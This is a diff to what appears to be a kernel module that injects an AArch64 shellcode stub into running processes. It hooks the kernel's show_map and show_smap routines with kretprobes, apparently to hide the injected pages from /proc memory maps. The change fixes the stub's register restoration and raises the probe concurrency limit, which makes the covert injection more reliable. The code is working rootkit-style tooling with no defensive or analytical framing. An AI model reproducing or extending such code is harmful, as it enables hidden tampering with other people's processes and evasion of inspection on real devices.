@@ -57,22 +57,24 @@ struct tr1inj_req {
 #define DATA_OFF	0x800
 #define SNAP_OFF	(DATA_OFF + 16)
 #define PROTO_HIDE_MIN_UID	10000
+#define PROTO_MAXACTIVE		1024
 
 /*
  * AArch64 stub: x0 = DATA_OFF address in the injected page.
  * The kernel already returns all registers except x0 and pc from pt_regs.
- * Only restore x0/x1/x2 (clobbered by the stub) and return to saved pc.
- * x16/x17 are IP0/IP1 scratch registers and are not restored.
+ * Restore x0/x1/x2/x17 and return to saved pc through x16. x16 (IP0) is
+ * the only register that stays clobbered because AArch64 needs a GPR for
+ * the indirect branch. x17 (IP1) is restored from the saved pt_regs.
  */
 static const u32 proto_shellcode[] = {
 	0xf9408810, /* ldr x16, [x0, #272] (saved pc) */
-	0xf9400811, /* ldr x17, [x0, #16] (saved x0) */
 	0xf9400001, /* ldr x1, [x0] (marker) */
 	0xf9400402, /* ldr x2, [x0, #8] (magic) */
 	0xf9000022, /* str x2, [x1] */
 	0xf9400c01, /* ldr x1, [x0, #24] (saved x1) */
 	0xf9401002, /* ldr x2, [x0, #32] (saved x2) */
-	0xaa1103e0, /* mov x0, x17 */
+	0xf9404c11, /* ldr x17, [x0, #152] (saved x17) */
+	0xf9400800, /* ldr x0, [x0, #16] (saved x0) */
 	0xd61f0200, /* br x16 */
 };
 
@@ -271,7 +273,7 @@ static struct kretprobe proto_map_kp = {
 	.entry_handler = seq_show_pre,
 	.handler = seq_show_ret,
 	.data_size = sizeof(struct seq_show_data),
-	.maxactive = 64,
+	.maxactive = PROTO_MAXACTIVE,
 	.kp.symbol_name = "show_map",
 };
 
@@ -279,7 +281,7 @@ static struct kretprobe proto_smap_kp = {
 	.entry_handler = seq_show_pre,
 	.handler = seq_show_ret,
 	.data_size = sizeof(struct seq_show_data),
-	.maxactive = 64,
+	.maxactive = PROTO_MAXACTIVE,
 	.kp.symbol_name = "show_smap",
 };
 
